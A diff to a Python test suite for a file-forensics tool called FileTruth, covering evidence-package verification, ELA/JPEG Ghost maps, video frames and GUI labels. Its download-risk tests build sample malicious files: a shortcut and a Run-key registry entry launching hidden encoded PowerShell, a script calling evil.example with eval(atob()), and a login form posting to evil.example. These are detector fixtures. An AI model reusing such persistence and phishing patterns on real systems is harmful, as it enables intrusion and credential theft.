+    check(not vres["valid"] and any("哈希不匹配" in e for e in vres["errors"]) and vres["package_sha256"] != cinfo["package_sha256"],
+          "verify_case 检出等长篡改 report.html（哈希不匹配）", str(vres["errors"]))
+    extra_case = os.path.join(tmpdir, "extra.ftcase")
+    _rewrite_case(case_path, extra_case, lambda n, d: d)
+    with _zipfile.ZipFile(extra_case, "a") as _za:
+        _za.writestr("extra.txt", "not declared")
+    vres = _case.verify_case(extra_case)
+    check(not vres["valid"] and any("未在清单" in e for e in vres["errors"]), "verify_case 检出清单外新增文件", str(vres["errors"]))
+    missing_case = os.path.join(tmpdir, "missing.ftcase")
+    _rewrite_case(case_path, missing_case, lambda n, d: None if n == "ela.png" else d)
+    vres = _case.verify_case(missing_case)
+    check(not vres["valid"] and any("缺少" in e for e in vres["errors"]), "verify_case 检出缺失声明文件", str(vres["errors"]))
+    badver_case = os.path.join(tmpdir, "badver.ftcase")
+    with _zipfile.ZipFile(badver_case, "w") as _zb:
+        _zb.writestr("manifest.json", json.dumps({"format": "ftcase", "version": "abc",
+                                                  "artifacts": [{"name": "report.json", "size": "oops", "sha256": "x"}]}))
+    vres = _case.verify_case(badver_case)
+    check(not vres["valid"] and any("版本字段无效" in e for e in vres["errors"]) and any("缺少声明的文件" in e for e in vres["errors"]),
+          "verify_case 对畸形 version / artifact size 返回错误而不崩溃", str(vres["errors"]))
+    cp = run("--case-verify", badver_case, "--json")
+    badver_json_ok = False
+    try:
+        bj = json.loads(cp.stdout.decode("utf-8"))
+        badver_json_ok = bj.get("valid") is False and cp.returncode == 2
+    except Exception:
+        pass
+    check(badver_json_ok, "CLI --case-verify --json 对畸形清单输出合法 JSON", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--case-create", splice, "-o", os.path.join(tmpdir, "cli.ftcase"))
+    co = cp.stdout.decode("utf-8", "replace")
+    check(cp.returncode == 0 and "证据包已生成" in co and os.path.isfile(os.path.join(tmpdir, "cli.ftcase")),
+          "CLI --case-create 生成证据包", f"rc={cp.returncode} out={co[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--case-verify", os.path.join(tmpdir, "cli.ftcase"), "--original", splice)
+    check(cp.returncode == 0 and "复验通过" in cp.stdout.decode("utf-8", "replace"),
+          "CLI --case-verify --original 复验通过", f"rc={cp.returncode} out={cp.stdout[:300]!r} err={cp.stderr[:200]!r}")
+    cp = run("--case-verify", tamper_case)
+    check(cp.returncode == 2, "CLI --case-verify 篡改证据包 -> rc 2", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--case-verify", os.path.join(tmpdir, "not_here.ftcase"))
+    check(cp.returncode == 3, "CLI --case-verify 文件不存在 -> rc 3", f"rc={cp.returncode}")
+    cp = run("--case-create", splice)
+    check(cp.returncode == 3, "CLI --case-create 缺少 -o -> rc 3", f"rc={cp.returncode}")
+    before_splice = open(splice, "rb").read()
+    cp = run("--case-create", splice, "-o", splice)
+    check(cp.returncode == 3 and open(splice, "rb").read() == before_splice, "CLI --case-create 输出与输入相同 -> rc 3 且不覆盖", f"rc={cp.returncode}")
+
+    # --- ELA / JPEG Ghost 线索图 ---
+    maps_dir = os.path.join(tmpdir, "maps")
+    maps = _shot.render_forensic_maps(splice, maps_dir)
+    check(all(os.path.isfile(maps[k]) and os.path.getsize(maps[k]) > 0 for k in ("ela_path", "ghost_path")),
+          "render_forensic_maps 生成 ela.png 与 jpeg_ghost.png", str(maps))
+    check(50 <= maps["ela"]["quality"] <= 95 and 50 <= maps["jpeg_ghost"]["best_quality"] <= 95 and maps["ela"]["mean_error"] >= 0,
+          "ELA / JPEG Ghost 质量与误差统计在合理范围", str(maps))
+    rep = analyze_file(splice)
+    fkeys = [f.title for f in rep.findings]
+    facts_txt = " | ".join(f"{k}:{v}" for k, v in dict(rep.facts).items())
+    check("ELA / JPEG Ghost 双压缩线索已计算" in fkeys and "ELA 重压缩误差" in facts_txt and "JPEG Ghost 估计质量" in facts_txt,
+          "图片分析自动附带 ELA / JPEG Ghost 线索事实", facts_txt[:300])
+    check(any("不能单独证明" in (f.detail or "") or "线索" in (f.title or "") for f in rep.findings if "ELA" in (f.title or "")),
+          "ELA / JPEG Ghost 明确标注仅为调查线索")
+    cp = run("--forensic-maps", os.path.join(tmpdir, "maps_cli"), splice)
+    check(cp.returncode == 1 and os.path.isfile(os.path.join(tmpdir, "maps_cli", "ela.png")) and os.path.isfile(os.path.join(tmpdir, "maps_cli", "jpeg_ghost.png")),
+          "CLI --forensic-maps 导出三张线索图（可疑图片 rc 1）", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--forensic-maps", os.path.join(tmpdir, "maps_bad"), os.path.join(SAMPLES, "notes.txt"))
+    check(cp.returncode == 3, "CLI --forensic-maps 非图片 -> rc 3", f"rc={cp.returncode}")
+
+    # --- 下载文件风险体检 ---
+    rdir = os.path.join(tmpdir, "risky")
+    os.makedirs(rdir)
+    def _mk(name, data):
+        p = os.path.join(rdir, name)
+        with open(p, "wb") as f:
+            f.write(data)
+        return p
+    def _lnk_bytes(flags, target="", args="", unicode=True):
+        import struct as _st
+        hdr = bytearray(76)
+        hdr[:4] = _st.pack("<I", 0x4C)
+        hdr[4:20] = b"\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00\x00\x00\x00\x46"
+        hdr[20:24] = _st.pack("<I", flags)
+        out = bytes(hdr)
+        for present, txt in ((4, ""), (8, target), (16, ""), (32, args), (64, "")):
+            if flags & present:
+                if unicode:
+                    out += _st.pack("<H", len(txt)) + txt.encode("utf-16-le")
+                else:
+                    out += _st.pack("<H", len(txt)) + txt.encode("latin-1")
+        return out
+    p = _mk("bad.lnk", _lnk_bytes(0x80 | 0x8 | 0x20, "C:\\Windows\\System32\\cmd.exe", "/c powershell -enc AAAA"))
+    rep = analyze_file(p)
+    check(rep.kind == "lnk" and rep.verdict == "danger" and "快捷方式指向高风险命令或脚本" in titles(rep),
+          ".lnk 指向 cmd + powershell -enc 判为高危", f"kind={rep.kind} verdict={rep.verdict} {titles(rep)}")
+    p = _mk("ok.lnk", _lnk_bytes(0x80 | 0x8, "C:\\Program Files\\App\\app.exe", ""))
+    rep = analyze_file(p)
+    check(rep.kind == "lnk" and rep.verdict == "clean", ".lnk 普通程序快捷方式判为未见异常", f"verdict={rep.verdict} {titles(rep)}")
+    def _lnk_linkinfo(local_path, rel_path, args):
+        import struct as _st
+        hdr = bytearray(76)
+        _st.pack_into("<I", hdr, 0, 0x4C)
+        hdr[4:20] = b"\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00\x00\x00\x00\x46"
+        _st.pack_into("<I", hdr, 20, 0x2 | 0x8 | 0x20 | 0x80)
+        _st.pack_into("<I", hdr, 60, 1)
+        local_b = local_path.encode("ascii") + b"\x00"
+        suffix_b = b"\x00"
+        vol = b"\x10\x00\x00\x00\x03" + b"\x00" * 11
+        lb_off = 0x24 + len(vol)
+        suf_off = lb_off + len(local_b)
+        lbu_off = suf_off + len(suffix_b)
+        lbu = local_path.encode("utf-16-le") + b"\x00\x00"
+        sufu_off = lbu_off + len(lbu)
+        body = vol + local_b + suffix_b + lbu + b"\x00\x00"
+        li_hdr = _st.pack("<IIIIIIIII", 0x24 + len(body), 0x24, 1, 0x24, lb_off, 0, suf_off, lbu_off, sufu_off)
+        strdata = _st.pack("<H", len(rel_path)) + rel_path.encode("utf-16-le")
+        strdata += _st.pack("<H", len(args)) + args.encode("utf-16-le")
+        strdata += _st.pack("<H", 0) * 3
+        return bytes(hdr) + li_hdr + body + strdata
+    p = _mk("linkinfo.lnk", _lnk_linkinfo("C:\\Windows\\System32\\cmd.exe", "..\\..\\Windows\\System32\\cmd.exe", "/c powershell -w hidden -enc AAAA"))
+    rep = analyze_file(p)
+    check(rep.kind == "lnk" and rep.verdict == "danger"
+          and any(k == "快捷方式目标" and v == "C:\\Windows\\System32\\cmd.exe" for k, v in rep.facts),
+          "LNK 同时含 LinkInfo 与相对路径时优先显示绝对目标路径", f"verdict={rep.verdict} facts={rep.facts[:3]}")
+    p = _mk("bad.url", b"[InternetShortcut]\nURL=javascript:alert(1)\n")
+    rep = analyze_file(p)
+    check(rep.kind == "url" and rep.verdict == "danger", ".url 使用 javascript: 协议判为高危", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("short.url", b"[InternetShortcut]\nURL=https://bit.ly/abc\n")
+    rep = analyze_file(p)
+    check(rep.kind == "url" and rep.verdict == "warn", ".url 短链接判为可疑", f"{rep.verdict} {titles(rep)}")
+    p = _mk("ok.url", b"[InternetShortcut]\nURL=https://example.com/\n")
+    rep = analyze_file(p)
+    check(rep.kind == "url" and rep.verdict == "clean", ".url 普通网址判为未见异常", f"{rep.verdict} {titles(rep)}")
+    p = _mk("bad.reg", b"Windows Registry Editor Version 5.00\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"x\"=\"powershell -w hidden -enc AAAA\"\r\n")
+    rep = analyze_file(p)
+    check(rep.kind == "reg" and rep.verdict == "danger", ".reg 写入 Run 隐藏命令判为高危", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("ok.reg", b"Windows Registry Editor Version 5.00\r\n[HKEY_CURRENT_USER\\Software\\Demo]\r\n\"Color\"=\"blue\"\r\n")
+    rep = analyze_file(p)
+    check(rep.kind == "reg" and rep.verdict == "clean", ".reg 普通注册表配置判为未见异常", f"{rep.verdict} {titles(rep)}")
+    p = _mk("bad.js", b'var s=new ActiveXObject("WScript.Shell"); var u="https://evil.example/x"; var b="' + b"A" * 100 + b'"; eval(atob(b));')
+    rep = analyze_file(p)
+    check(rep.kind == "script" and rep.verdict == "danger" and "脚本疑似具备恶意下载/执行特征" in titles(rep),
+          ".js 含 ActiveX/外链/长 Base64/eval 判为高危", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("benign.js", b"function add(a, b) { return a + b; }\nconsole.log(add(1, 2));\n")
+    rep = analyze_file(p)
+    check(rep.kind == "script" and rep.verdict != "danger", ".js 普通脚本不误判高危", f"{rep.verdict} {titles(rep)}")
+    p = _mk("page.hta", b"<html><script>var x=1;</script></html>")
+    rep = analyze_file(p)
+    check(rep.kind == "hta" and rep.verdict in ("warn", "danger") and "HTML 应用程序 (.hta) 可执行脚本" in titles(rep),
+          ".hta 提示可执行脚本风险", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("bad.html", b'<html><form action="https://evil.example/login"><input name=pwd></form><script>eval(atob("AAAA"))</script></html>')
+    rep = analyze_file(p)
+    check(rep.kind == "html" and rep.verdict == "danger", ".html 含外发登录表单/eval 判为高危", f"{rep.kind} {rep.verdict} {titles(rep)}")
+    p = _mk("ok.html", b'<!doctype html><html><head><title>Hello</title></head><body><h1>Hello</h1></body></html>')
+    rep = analyze_file(p)
+    check(rep.kind == "html" and rep.verdict == "clean", ".html 普通静态页面判为未见异常", f"{rep.verdict} {titles(rep)}")
+    p = _mk("invoice.pdf.js", b"var x = 1;\n")
+    rep = analyze_file(p)
+    check(rep.verdict == "danger" and "文件名使用双扩展名伪装" in titles(rep), "双扩展名 invoice.pdf.js 判为高危", f"{rep.verdict} {titles(rep)}")
+    _u16_cases = [
+        ("u16.reg", 'Windows Registry Editor Version 5.00\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n"x"="powershell -w hidden -enc AAAA"\r\n'.encode("utf-16-le"), "reg", "danger"),
+        ("u16.url", b"[InternetShortcut]\r\nURL=javascript:alert(1)\r\n".decode("ascii").encode("utf-16-le"), "url", "danger"),
+        ("u16.html", b'<html><form action="https://evil.example/x"></form><script>eval(atob("AAAA"))</script></html>'.decode("ascii").encode("utf-16-le"), "html", "danger"),
+        ("u16.js", b'var s=new ActiveXObject("WScript.Shell"); eval(atob("AAAA"));'.decode("ascii").encode("utf-16-le"), "script", "warn"),
+    ]
+    _u16_ok = True
+    _u16_detail = []
+    for _nm, _raw0, _ek, _ev in _u16_cases:
+        for _pref, _bytes in (("bom", b"\xff\xfe" + _raw0), ("nobom", _raw0)):
+            _rp = analyze_file(_mk(_pref + "_" + _nm, _bytes))
+            _u16_detail.append((_pref + "_" + _nm, _rp.kind, _rp.verdict))
+            if _rp.kind != _ek or _rp.verdict != _ev:
+                _u16_ok = False
+        _bp = analyze_file(_mk("be_" + _nm, b"\xfe\xff" + _raw0.decode("utf-16-le").encode("utf-16-be")))
+        if _bp.kind != _ek or _bp.verdict != _ev:
+            _u16_ok = False
+    check(_u16_ok, "UTF-16 LE（带/不带 BOM）与 BE 的 .reg/.url/.html/.js 均能识别为对应类型并判高危", str(_u16_detail))
+    # ISO9660 镜像含可执行文件
+    import struct as _st2
+    def _iso_rec(lba, length, flags, name):
+        nb = name if isinstance(name, bytes) else name.encode("ascii")
+        rl = (33 + len(nb) + 1) // 2 * 2
+        rec = bytearray(rl)
+        rec[0] = rl
+        rec[2:6] = _st2.pack("<I", lba)
+        rec[6:10] = _st2.pack(">I", lba)
+        rec[10:14] = _st2.pack("<I", length)
+        rec[14:18] = _st2.pack(">I", length)
+        rec[25] = flags
+        rec[32] = len(nb)
+        rec[33:33 + len(nb)] = nb
+        return rec
+    pvd = bytearray(2048)
+    pvd[0] = 1
+    pvd[1:6] = b"CD001"
+    pvd[6] = 1
+    rootrec = _iso_rec(18, 2048, 2, b"\x00")
+    pvd[156:156 + len(rootrec)] = rootrec
+    dirdata = bytearray(2048)
+    fdir = _iso_rec(19, 100, 0, "EVIL.EXE;1")
+    dirdata[:len(fdir)] = fdir
+    img = bytearray(32768 + 2048 + 2048 + 100)
+    img[32768:32768 + 2048] = pvd
+    img[32768 + 4096:32768 + 4096 + 2048] = dirdata
+    p = _mk("evil.iso", bytes(img))
+    rep = analyze_file(p)
+    ftxt = " | ".join(f"{k}:{v}" for k, v in dict(rep.facts).items())
+    check(rep.kind == "diskimage" and rep.verdict == "warn" and "EVIL.EXE" in ftxt and "光盘镜像内含可执行或脚本文件" in titles(rep),
+          ".iso 镜像解析目录并提示内含可执行文件", f"{rep.kind} {rep.verdict} {titles(rep)} facts={ftxt[:200]}")
+    p = _mk("fake.img", b"not an iso image" * 20)
+    rep = analyze_file(p)
+    check(rep.kind == "diskimage" and rep.verdict == "warn", "非 ISO 的 .img 镜像给出容器类可疑提示", f"{rep.kind} {rep.verdict} {titles(rep)}")
+
+    # --- ffmpeg 视频帧级分析 ---
+    rep = analyze_file(os.path.join(SAMPLES, "video_ok.mp4"))
+    check(rep.video_frames is not None and "available" in rep.video_frames, "视频报告带 video_frames 字段", str(rep.video_frames))
+    orig_find_ff = _vf.find_ffmpeg
+    _vf.find_ffmpeg = lambda: None
+    try:
+        rep = analyze_file(os.path.join(SAMPLES, "video_ok.mp4"))
+        check(rep.verdict == "clean" and rep.video_frames and rep.video_frames.get("available") is False and "未检测到 ffmpeg" in titles(rep),
+              "无 ffmpeg 时自动回退容器分析且不误判（仅 info）", f"verdict={rep.verdict} vf={rep.video_frames} {titles(rep)}")
+    finally:
+        _vf.find_ffmpeg = orig_find_ff
+    ffmpeg_exe = _vf.find_ffmpeg()
+    if ffmpeg_exe:
+        real_mp4 = os.path.join(tmpdir, "real_video.mp4")
+        try:
+            subprocess.run([ffmpeg_exe, "-y", "-v", "error", "-f", "lavfi", "-i", "testsrc=duration=1:size=160x120:rate=10",
+                            "-pix_fmt", "yuv420p", real_mp4], capture_output=True, timeout=40)
+        except Exception:
+            pass
+        if os.path.isfile(real_mp4) and os.path.getsize(real_mp4) > 0:
+            rep = analyze_file(real_mp4)
+            fact_keys = [k for k, v in rep.facts]
+            check(rep.video_frames.get("available") and rep.video_frames.get("decoded") and "ffmpeg 帧级分析" in fact_keys,
+                  "ffmpeg 可用时执行场景/黑场/冻结帧级分析", f"{rep.video_frames} facts={fact_keys} {titles(rep)}")
+            thumbs = _vf.export_video_thumbnails(real_mp4, os.path.join(tmpdir, "vthumbs_direct"))
+            check(len(thumbs) >= 1 and all(os.path.isfile(t["path"]) and t["size"] > 0 for t in thumbs),
+                  "export_video_thumbnails 导出有效缩略图", str(thumbs))
+            cp = run("--video-frames", os.path.join(tmpdir, "vthumbs_cli"), real_mp4)
+            vdir_cli = os.path.join(tmpdir, "vthumbs_cli")
+            jpgs = [fn for fn in os.listdir(vdir_cli)] if os.path.isdir(vdir_cli) else []
+            check(cp.returncode == 0 and len(jpgs) >= 1 and "视频帧缩略图已保存" in cp.stderr.decode("utf-8", "replace"),
+                  "CLI --video-frames 导出视频帧缩略图", f"rc={cp.returncode} files={jpgs[:3]} err={cp.stderr[:200]!r}")
+        else:
+            check(True, "ffmpeg 测试视频生成失败，跳过真实帧导出检查")
+    else:
+        check(True, "当前环境无 ffmpeg，跳过真实帧级分析与缩略图导出检查")
+    cp = run("--video-frames", os.path.join(tmpdir, "vthumbs_bad"), os.path.join(SAMPLES, "video_ok.mp4"))
+    if ffmpeg_exe:
+        check(cp.returncode == 3, "CLI --video-frames 合成不可解码 MP4 -> rc 3 并说明原因", f"rc={cp.returncode} err={cp.stderr[:200]!r}")
+    else:
+        check(cp.returncode == 3, "CLI --video-frames 无 ffmpeg -> rc 3", f"rc={cp.returncode}")
 
     print("== 国际化与首次启动语言选择 ==")
     from filetruth import i18n
@@ -812,6 +1473,11 @@ def main():
         "print('BTN_PASTE=' + app.btn_paste.cget('text'))\n"
         "print('BTN_TREE=' + app.btn_tree.cget('text'))\n"
         "print('BTN_HIST=' + app.btn_history.cget('text'))\n"
+        "print('BTN_MANIFEST=' + app.btn_manifest_gen.cget('text'))\n"
+        "print('BTN_TIMELINE=' + app.btn_timeline.cget('text'))\n"
+        "print('BTN_CASEMAKE=' + app.btn_case_make.cget('text'))\n"
+        "print('BTN_CASEVERIFY=' + app.btn_case_verify.cget('text'))\n"
+        "print('BTN_VFRAMES=' + app.btn_vframes.cget('text'))\n"
         "print('TITLE=' + root.title())\n"
         "root.destroy()\n"
     )
@@ -819,7 +1485,10 @@ def main():
     gout = cp.stdout.decode("utf-8", "replace")
     check("BTN=Choose files…" in gout and "TITLE=File Authenticity Check · FileTruth" in gout
           and "BTN_HEAT=Screenshot heatmap..." in gout and "BTN_PASTE=Paste screenshot" in gout
-          and "BTN_TREE=Folder compare..." in gout and "BTN_HIST=History ledger..." in gout,
+          and "BTN_TREE=Folder compare..." in gout and "BTN_HIST=History ledger..." in gout
+          and "BTN_MANIFEST=Generate manifest..." in gout and "BTN_TIMELINE=File timeline..." in gout
+          and "BTN_CASEMAKE=Create case package..." in gout and "BTN_CASEVERIFY=Verify case..." in gout
+          and "BTN_VFRAMES=Video frames..." in gout,
           "英文 GUI 按钮（含新增按钮）与窗口标题", f"out={gout!r} err={cp.stderr.decode('utf-8','replace')[:300]!r}")
 
     print("== 新功能国际化与翻译覆盖 ==")
@@ -880,6 +1549,49 @@ def main():
     hout = cp.stdout.decode("utf-8", "replace")
     check(cp.returncode == 0 and "No scan records in the ledger yet" in hout and not has_cjk(hout),
           "英文输出：历史台账空列表", f"rc={cp.returncode} out={hout[:200]!r}")
+    cp = run_i18n(env_i18n_en, "--make-manifest", mdir2, "-o", os.path.join(tmpdir, "en_manifest.txt"))
+    mout = cp.stdout.decode("utf-8", "replace")
+    check(cp.returncode == 0 and "Checksum manifest generated" in mout and not has_cjk(mout),
+          "英文输出：CLI --make-manifest", f"rc={cp.returncode} out={mout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run_i18n(env_i18n_en, "--verify", os.path.join(tmpdir, "en_manifest.txt"), "--base", mdir2)
+    vout = cp.stdout.decode("utf-8", "replace")
+    check(cp.returncode == 0 and "[OK]" in vout and not has_cjk(vout),
+          "英文输出：CLI --verify 生成清单", f"rc={cp.returncode} out={vout[:200]!r} err={cp.stderr[:200]!r}")
+    en_tl_html = os.path.join(tmpdir, "timeline_en.html")
+    cp = run_i18n(env_i18n_en, rev_pdf, "--html", en_tl_html)
+    tout = cp.stdout.decode("utf-8", "replace")
+    terr = cp.stderr.decode("utf-8", "replace")
+    with open(en_tl_html, encoding="utf-8") as f:
+        then = f.read()
+    check(cp.returncode == 1 and "Modified time is earlier than created time" in tout and "File timeline" in tout
+          and "Modified time is earlier than created time" in then and not has_cjk(tout) and not has_cjk(terr) and not has_cjk(then),
+          "英文输出：时间线与 HTML 报告无中文残留", f"rc={cp.returncode} out={tout[:200]!r}")
+    en_maps = os.path.join(tmpdir, "maps_en")
+    cp = run_i18n(env_i18n_en, "--forensic-maps", en_maps, os.path.join("samples", "splice_screenshot.jpg"))
+    fout = cp.stdout.decode("utf-8", "replace")
+    ferr = cp.stderr.decode("utf-8", "replace")
+    check(cp.returncode == 1 and os.path.isfile(os.path.join(en_maps, "ela.png")) and not has_cjk(fout) and not has_cjk(ferr),
+          "英文输出：CLI --forensic-maps", f"rc={cp.returncode} err={ferr[:200]!r}")
+    en_case = os.path.join(tmpdir, "en_case.ftcase")
+    cp = run_i18n(env_i18n_en, "--case-create", os.path.join("samples", "splice_screenshot.jpg"), "-o", en_case)
+    cout = cp.stdout.decode("utf-8", "replace")
+    with _zipfile.ZipFile(en_case) as _zf:
+        en_case_html = _zf.read("report.html").decode("utf-8")
+        en_case_json = _zf.read("report.json").decode("utf-8")
+    check(cp.returncode == 0 and "Case package created" in cout and not has_cjk(cout)
+          and not has_cjk(en_case_html) and not has_cjk(en_case_json),
+          "英文输出：证据包报告无中文残留", f"rc={cp.returncode} out={cout[:200]!r}")
+    cp = run_i18n(env_i18n_en, os.path.join(tmpdir, "risky", "bad.html"))
+    rout = cp.stdout.decode("utf-8", "replace")
+    rerr = cp.stderr.decode("utf-8", "replace")
+    check(cp.returncode == 2 and "Web page contains high-risk form submission" in rout
+          and not has_cjk(rout) and not has_cjk(rerr),
+          "英文输出：高风险 HTML/脚本体检", f"rc={cp.returncode} out={rout[:200]!r}")
+    cp = run_i18n(env_i18n_en, os.path.join(tmpdir, "risky", "evil.iso"))
+    iout = cp.stdout.decode("utf-8", "replace")
+    ierr = cp.stderr.decode("utf-8", "replace")
+    check(cp.returncode == 1 and "EVIL.EXE" in iout and not has_cjk(iout) and not has_cjk(ierr),
+          "英文输出：ISO 镜像内可执行文件提示", f"rc={cp.returncode} out={iout[:200]!r}")
     cp = run_i18n(env_i18n, "--lang", "ja", os.path.join("samples", "video_ok.mp4"))
     jout = cp.stdout.decode("utf-8", "replace")
     check(cp.returncode == 0 and "ストリーミング最適化済み" in jout, "日文输出：MP4 取证标签", f"rc={cp.returncode} out={jout[:300]!r}")
@@ -914,9 +1626,13 @@ def main():
             time.sleep(0.05)
         root.update()
         check(len(app.reports) == 1, "GUI 后台分析写入结果")
-        check(all(hasattr(app, n) for n in ("btn_paste", "btn_heat", "btn_tree", "btn_history")),
-              "GUI 已创建粘贴截图/热力图/文件夹对比/历史台账按钮")
-        check(app.btn_heat.cget("text") == "截图热力图…" and app.btn_history.cget("text") == "历史台账…",
+        check(all(hasattr(app, n) for n in ("btn_paste", "btn_heat", "btn_tree", "btn_history",
+                                             "btn_manifest_gen", "btn_timeline", "btn_case_make", "btn_case_verify", "btn_vframes")),
+              "GUI 已创建粘贴截图/热力图/文件夹对比/历史台账及六项新功能按钮")
+        check(app.btn_heat.cget("text") == "截图热力图…" and app.btn_history.cget("text") == "历史台账…"
+              and app.btn_manifest_gen.cget("text") == "生成校验清单…" and app.btn_timeline.cget("text") == "文件时间线…"
+              and app.btn_case_make.cget("text") == "生成证据包…" and app.btn_case_verify.cget("text") == "验证据包…"
+              and app.btn_vframes.cget("text") == "视频帧…",
               "GUI 新按钮中文文案正确")
         check(hasattr(app, "menu_chk") and app.menu_var.get() == shellmenu.is_installed(), "GUI 右键菜单开关状态与系统一致")
         if sys.platform == "win32":
@@ -959,11 +1675,26 @@ def main():
             app._show_heatmap()
             root.update()
             tops = [w for w in root.winfo_children() if isinstance(w, tk.Toplevel)]
-            check(len(tops) >= 1, "GUI 截图热力图预览窗口可打开", str(tops))
+            check(len(tops) >= 1 and len(getattr(tops[0], "_photos", [])) == 3,
+                  "GUI 截图热力图/ELA/JPEG Ghost 三栏预览窗口可打开", str(tops))
+            for w in tops:
+                w.destroy()
+            p_pdf = os.path.join(SAMPLES, "clean.pdf")
+            app.add_file(p_pdf)
+            deadline = time.time() + 15
+            while time.time() < deadline and p_pdf not in app.reports:
+                root.update()
+                time.sleep(0.05)
+            root.update()
+            app.tree.selection_set(app.path_to_iid[p_pdf])
+            app._show_timeline()
+            root.update()
+            tops = [w for w in root.winfo_children() if isinstance(w, tk.Toplevel)]
+            check(len(tops) >= 1, "GUI 文件时间线窗口可打开", str(tops))
             for w in tops:
                 w.destroy()
         except Exception as e:
-            check(False, "GUI 截图热力图预览窗口", f"{type(e).__name__}: {e}")
+            check(False, "GUI 截图热力图/时间线预览窗口", f"{type(e).__name__}: {e}")
         # 历史台账窗口（使用临时配置目录，避免写入真实用户目录）
         old_cfg_env = os.environ.get("FILETRUTH_CONFIG_DIR")
         os.environ["FILETRUTH_CONFIG_DIR"] = os.path.join(tmpdir, "cfg_gui_hist")
@@ -981,6 +1712,22 @@ def main():
                 os.environ.pop("FILETRUTH_CONFIG_DIR", None)
             else:
                 os.environ["FILETRUTH_CONFIG_DIR"] = old_cfg_env
+        # 分析失败（文件不存在）后选中该行应展示错误，而不是永久显示“正在分析”
+        _missing_gui = os.path.join(tmpdir, "missing_gui.png")
+        app.add_file(_missing_gui)
+        _deadline = time.time() + 10
+        while time.time() < _deadline and _missing_gui not in getattr(app, "errors", {}):
+            root.update()
+            time.sleep(0.05)
+        root.update()
+        _err_detail = ""
+        if _missing_gui in getattr(app, "errors", {}) and _missing_gui in app.path_to_iid:
+            app.tree.selection_set(app.path_to_iid[_missing_gui])
+            app._on_select(None)
+            root.update()
+            _err_detail = app.detail.get("1.0", "end")
+        check("分析失败" in _err_detail and "正在分析" not in _err_detail,
+              "GUI 分析失败后详情显示错误而非一直等待", _err_detail[:160])
         root.destroy()
     except Exception as e:
         check(False, "GUI 冒烟", f"{type(e).__name__}: {e}")
